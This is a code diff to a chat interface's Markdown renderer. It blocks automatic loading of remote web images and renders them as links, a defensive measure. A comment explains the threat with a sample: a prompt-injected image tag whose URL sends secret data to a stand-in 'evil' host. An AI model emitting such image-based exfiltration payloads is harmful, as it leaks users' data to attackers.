@@ -175,18 +175,24 @@ function unescapeHtml(s: string): string {
 }
 
 /**
- * Web and data: images load as they are; a file of the conversation (a path,
- * file:) waits in data-src until the Markdown component reads it.
+ * data: images load as they are; a file of the conversation (a path, file:) waits in
+ * data-src until the Markdown component reads it. A web image is never fetched: the
+ * URL could carry data out (a prompt injection writes <img src="https://evil/?d=secret">),
+ * so it shows as a link the user opens in the browser if they choose. The page's CSP
+ * (img-src) blocks it too.
  */
 function inlineImageHtml(img: InlineImage): string {
+  if (/^https?:/i.test(img.src)) {
+    const label = t('message.remoteImage', { alt: img.alt || img.src })
+    return `<a class="remote-img" href="${escapeHtml(img.src)}" title="${escapeHtml(img.src)}">${escapeHtml(label)}</a>`
+  }
   // A bare number is pixels, as in the HTML attribute.
   const css = (prop: string, v: string | undefined) => (v ? `${prop}:${v}${/\d$/.test(v) ? 'px' : ''};` : '')
   const style = css('width', img.width) + css('height', img.height)
-  const remote = /^(?:https?:|data:image\/)/i.test(img.src)
   return (
     `<img class="inline-img" alt="${escapeHtml(img.alt)}" title="${escapeHtml(img.alt)}"` +
     (style ? ` style="${style}"` : '') +
-    (remote ? ` src="${escapeHtml(img.src)}">` : ` data-src="${escapeHtml(img.src)}">`)
+    (/^data:image\//i.test(img.src) ? ` src="${escapeHtml(img.src)}">` : ` data-src="${escapeHtml(img.src)}">`)
   )
 }
 
@@ -242,6 +248,10 @@ const md = new Marked({
     html({ text }) {
       const img = inlineImage(text)
       return img ? inlineImageHtml(img) : escapeHtml(text)
+    },
+    // ![alt](src): the same rules as <img>, so a web image is a link and a file is read from disk.
+    image({ href, text }) {
+      return inlineImageHtml({ src: href, alt: text })
     },
     code({ text, lang }) {
       const label = (lang ?? '').trim().split(/\s+/)[0]
